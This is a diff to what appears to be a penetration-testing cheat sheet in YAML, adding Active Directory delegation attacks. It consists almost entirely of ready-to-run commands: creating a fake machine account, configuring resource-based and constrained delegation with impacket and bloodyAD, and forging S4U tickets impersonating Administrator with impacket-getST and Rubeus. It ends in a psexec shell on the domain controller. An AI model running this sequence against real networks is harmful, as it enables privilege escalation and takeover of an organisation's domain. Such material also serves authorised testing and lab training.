@@ -12,7 +12,7 @@ commands:
 
       # --- RBCD (need write access to msDS-AllowedToActOnBehalfOfOtherIdentity) ---
       # RBCD - create machine account 
-      impacket-addcomputer senshu.local/sec_user:'P@ssw0rd' -computer-name 'FAKE01$' -computer-pass 'FakePass123' -dc-ip 10.10.10.27
+      impacket-addcomputer senshu.local/sec_user:'P@ssw0rd' -computer-name 'FAKE01' -computer-pass 'FakePass123' -dc-ip 10.10.10.27
 
       # RBCD — configure delegation from fake computer to target
       impacket-rbcd senshu.local/sec_user:'P@ssw0rd' -delegate-from 'FAKE01$' -delegate-to 'TARGET$' -dc-ip 10.10.10.27 -action write
@@ -25,10 +25,26 @@ commands:
       # Use the ticket
       export KRB5CCNAME=Administrator.ccache
       impacket-psexec senshu.local/Administrator@TARGET.senshu.local -k -no-pass
+
+      # --- Constrained Delegation Setup via bloodyAD (needs SeEnableDelegationPrivilege) ---
+      # Set the allowed-to-delegate-to service on the account
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 set object sec_user msDS-AllowedToDelegateTo -v 'cifs/DC01.senshu.local'
+
+      # Enable protocol transition (S4U2Self — allows impersonating any user)
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 add uac sec_user -f TRUSTED_TO_AUTH_FOR_DELEGATION
+
+      # Request service ticket impersonating Administrator via S4U
+      impacket-getST senshu.local/sec_user -hashes :NTHASH -spn cifs/DC01.senshu.local -impersonate Administrator -dc-ip 10.10.10.27
+      export KRB5CCNAME=Administrator.ccache
+      impacket-psexec senshu.local/Administrator@DC01.senshu.local -k -no-pass
   - have: Shell
     cmd: |
       # RBCD from Windows
       Set-ADComputer TARGET -PrincipalsAllowedToDelegateToAccount FAKE01$
+
+      # Enumerate delegation settings from Windows
+      Get-ADObject -Filter {(msDS-AllowedToDelegateTo -ne "$null") -or (TrustedForDelegation -eq $true)} -Properties msDS-AllowedToDelegateTo,TrustedForDelegation | Select-Object Name,msDS-AllowedToDelegateTo,TrustedForDelegation
+
       .\Rubeus.exe s4u /user:FAKE01$ /rc4:NTHASH /impersonateuser:Administrator /msdsspn:cifs/TARGET.senshu.local /ptt
 phase:
   - Exploitation
